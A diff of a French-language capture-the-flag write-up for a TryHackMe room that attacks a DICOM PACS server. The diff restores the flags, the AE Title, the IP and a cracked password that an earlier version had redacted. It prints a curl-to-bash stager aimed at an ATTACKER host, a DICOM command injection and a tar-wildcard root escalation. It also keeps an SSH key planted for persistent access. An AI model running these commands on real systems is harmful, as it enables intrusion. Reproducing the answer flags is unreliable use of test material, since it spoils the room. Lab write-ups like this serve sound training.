@@ -1,23 +1,22 @@
 # Cypher Creek Clinic — What's the Diagnosis? (Advent of Cyber 2026)
 
 **Plateforme :** TryHackMe — Advent of Cyber 2026
-**OS :** Linux (Ubuntu 24.04)
+**IP :** `10.130.135.202` · **OS :** Linux (Ubuntu 24.04, `tryhackme-2404`)
 **Type :** réseau / DICOM-PACS → web OSINT → RCE → privesc Linux
 
-> Version **publiable** : flags, *AE Title* exact, mot de passe et IP **caviardés**.
-> Seule la méthodologie est publiée. Valeurs complètes : local + NAS uniquement.
+> Archive **perso** (dépôt privé). Valeurs complètes — flags, AE Title, mot de passe.
 
 | Flag | Valeur |
 |------|--------|
-| AE Title | `[REDACTED]` |
-| user.txt | `THM{...}` *(redacted)* |
-| root.txt | `THM{...}` *(redacted)* |
+| AE Title | `CCPACS7QK2XM4RT9` |
+| user.txt | `THM{th1s_institut1on_run5_sh3lls}` |
+| root.txt | `THM{d4shing_thr0ugh_th3_sh3ll}` |
 
 ---
 
 ## 0. Surface
 
-`nmap -Pn -p-` sur la cible :
+`nmap -Pn -p-` sur `10.130.135.202` :
 
 | Port | Service | Détail |
 |------|---------|--------|
@@ -33,7 +32,7 @@ Le cœur de la room est le **serveur PACS DICOM** sur 11112. Toute association r
 # oracle pynetdicom : le code de rejet dit POURQUOI l'association échoue
 from pynetdicom import AE
 ae = AE(ae_title=b'FINDSCU')
-assoc = ae.associate(TARGET, 11112, ae_title=b'GUESS')
+assoc = ae.associate('10.130.135.202', 11112, ae_title=b'GUESS')
 print(assoc.acceptor.primitive.diagnostic)  # 7 = Called AET inconnu, 3 = Calling AET inconnu
 ```
 
@@ -41,40 +40,42 @@ print(assoc.acceptor.primitive.diagnostic)  # 7 = Called AET inconnu, 3 = Callin
 
 Erreur classique : brute-forcer le Called AET (noms de vendeurs PACS, vocabulaire
 médical, thème « Bandit Yeti », handles OSINT, rockyou, `passdb` nmap…).
-**Tout échoue.** L'AET est une chaîne **aléatoire** (`[A-Z0-9]{16}`) : par construction
-elle n'est pas devinable. Un *AE Title* se comporte ici comme un mot de passe —
-si c'est du random, on arrête de bruter et on **cherche la fuite**.
+**Tout échoue.** L'AET `CCPACS7QK2XM4RT9` est une chaîne **aléatoire** (`[A-Z0-9]{16}`) :
+par construction elle n'est pas devinable. Un *AE Title* se comporte ici comme un mot
+de passe — si c'est du random, on arrête de bruter et on **cherche la fuite**.
 
 Le chemin passe par le portail web (8080), la ville de Cypher Creek :
 
-1. **Forum *Town Cryer*.** Thread « Password managers – worth it? » : un habitant
-   (`F1r3wall_Phil`) explique exactement l'attaque — passer les posts publics d'un
-   membre dans une wordlist, « un mot qu'ils aiment + une année ». Un autre membre
-   se vante de **réutiliser le même mot de passe partout** et laisse traîner, dans un
-   autre fil, le nom de son chien/dessert (`#...pie`).
+1. **Forum *Town Cryer*.** Thread « Password managers – worth it? » : `F1r3wall_Phil`
+   explique exactement l'attaque — passer les posts publics d'un membre dans une
+   wordlist, « un mot qu'ils aiment + une année ». `RidgeRunner_84` répond qu'il
+   **réutilise le même mot de passe partout**, et dans le thread « Cobble's Bakery »
+   laisse traîner `#cherrypie` (le nom de son chien/dessert).
 
 2. **Crack du mot de passe réutilisé.**
    ```bash
-   cewl -d 3 -m 4 http://TARGET:8080/<profil-du-membre> -w words.txt
-   # mutation : mot aimé + chaque année 1970..2026 + casses/leet
+   cewl -d 3 -m 4 http://10.130.135.202:8080/<profil-RidgeRunner_84> -w words.txt
+   # mutation : cherrypie + chaque année 1970..2026 + casses/leet
    ```
-   → un candidat `Motaimé<ANNÉE>` valide **à la fois** sur le forum et sur le réseau
-   social interne **PeakBook** (réutilisation confirmée). *(valeur caviardée)*
+   → `RidgeRunner_84 : Cherrypie1991`, valide **à la fois** sur Town Cryer et sur le
+   réseau social interne **PeakBook** (réutilisation confirmée).
 
-3. **Messagerie privée PeakBook.** Connecté sous l'identité du membre, sa boîte de
-   réception privée contient un échange de chantage visant le médecin de la clinique,
-   avec une **pièce jointe : une photo de la console radiologique**.
+3. **Messagerie privée PeakBook.** Connecté sous l'identité « Ben Dit » (= *Bandit*,
+   le Yeti), sa boîte de réception privée (`/peakbook/messages/11`) contient un
+   chantage visant `Dr Will Wellby` (médecin de la clinique), avec une **pièce jointe :
+   une photo de la console radiologique**.
    ```bash
-   # la pièce jointe est servie par id séquentiel → IDOR trivial
-   curl -s http://TARGET:8080/peakbook/attachment/<N> -o console.jpg
+   # pièce jointe servie par id séquentiel → IDOR trivial
+   curl -s http://10.130.135.202:8080/peakbook/attachment/13 -o console.jpg
    tesseract console.jpg - --psm 6        # OCR
    ```
-   L'OCR révèle la config de la station : **Called AE Title**, *Calling/Local AE*
-   (`HAYWRD_XR1`), et l'adresse du PACS. C'est **là** qu'est l'AET.
+   L'OCR révèle la config de la station :
+   **Called AE Title : `CCPACS7QK2XM4RT9`** · *Calling/Local AE* : `HAYWRD_XR1` ·
+   County PACS (Orthanc) `10.81.79.225`.
 
 4. **Confirmation C-ECHO.**
    ```bash
-   echoscu -aet HAYWRD_XR1 -aec <CALLED_AET> TARGET 11112   # Association accepted
+   echoscu -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 10.130.135.202 11112   # Association accepted
    ```
 
 > **Leçon n°1 :** un *Called AE Title* aléatoire ne se brute pas. L'info de config
@@ -100,12 +101,11 @@ ds.InstitutionName = "$(curl -s http://ATTACKER:8000/<tag>)"   # OOB probe
 ```
 
 ```bash
-# une fois l'injection confirmée, weaponisation : dépôt d'une clé SSH
-# dans ~orthanc/.ssh/authorized_keys via un stager
-#   InstitutionName = $(curl -s http://ATTACKER:8000/s|bash)
-storescu -aet HAYWRD_XR1 -aec <CALLED_AET> TARGET 11112 pwn.dcm
-ssh -i id_dicom orthanc@TARGET          # uid=116(orthanc)
-cat /var/lib/orthanc/user.txt           # THM{...} (redacted)
+# injection confirmée → weaponisation : dépôt d'une clé SSH dans ~orthanc/.ssh
+#   InstitutionName = $(curl -s http://ATTACKER:8000/s|bash)   # s = stager clé SSH
+storescu -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 10.130.135.202 11112 pwn.dcm
+ssh -i id_dicom orthanc@10.130.135.202          # uid=116(orthanc), home /var/lib/orthanc
+cat /var/lib/orthanc/user.txt                   # THM{th1s_institut1on_run5_sh3lls}
 ```
 
 > **Leçon n°2 :** sur un PACS, la surface la plus percutante n'est pas l'association,
@@ -122,7 +122,7 @@ cat /etc/cron.d/orthanc-backup
 ```
 
 Le dossier `archive/` appartient à `orthanc` (notre compte) et le script archive `*`
-sans `--` ni chemin relatif protégé. Le glob permet d'injecter des **options** `tar`
+sans `--` ni chemin protégé. Le glob permet d'injecter des **options** `tar`
 (GTFOBins `--checkpoint` / `--checkpoint-action=exec`) :
 
 ```bash
@@ -131,20 +131,22 @@ echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' > shell.sh
 touch -- '--checkpoint=1'
 touch -- '--checkpoint-action=exec=sh shell.sh'
 # au prochain passage du cron (≤ 5 min) :
-/tmp/rootbash -p -c 'id; cat /root/root.txt'    # euid=0 → THM{...} (redacted)
+/tmp/rootbash -p -c 'id; cat /root/root.txt'    # euid=0 → THM{d4shing_thr0ugh_th3_sh3ll}
 ```
 
-> **Leçon n°3 :** `tar *` dans un cron root, sur un dossier inscriptible par un
-> service compromis, = exécution de code root. Classique mais toujours payant.
+## 4. Nettoyage
+
+Supprimé : SUID `rootbash`, fichiers `--checkpoint*` / `shell.sh`, artefacts `/tmp`.
+Clé SSH `orthanc` laissée en place pour conserver l'accès (foothold).
 
 ## Chaîne complète
 
 ```
-OSINT forum (réutilisation de mdp)
-  → crack CeWL + année  → messagerie privée PeakBook
-  → IDOR pièce jointe → OCR photo console = AE Title
-  → DICOM C-STORE : injection de commande via InstitutionName → shell orthanc (user)
-  → tar wildcard --checkpoint dans un cron root → root
+OSINT forum (RidgeRunner_84 réutilise son mdp)
+  → crack CeWL + année = Cherrypie1991  → messagerie privée PeakBook (Ben Dit)
+  → IDOR pièce jointe → OCR photo console = AE Title CCPACS7QK2XM4RT9
+  → DICOM C-STORE : injection de commande via InstitutionName → shell orthanc (user.txt)
+  → tar wildcard --checkpoint dans un cron root → root.txt
 ```
 
 ## Remédiation (côté clinique)
@@ -161,8 +163,3 @@ OSINT forum (réutilisation de mdp)
 
 `nmap`, `pynetdicom`/`pydicom`, `dcmtk` (echoscu/storescu/findscu/movescu), `cewl`,
 `tesseract`, `python-requests`, `ffuf`, `ssh-keygen`.
-
----
-
-*Flags, AE Title, mot de passe et IP volontairement caviardés (room active — AoC 2026).
-Version complète conservée en local + NAS.*
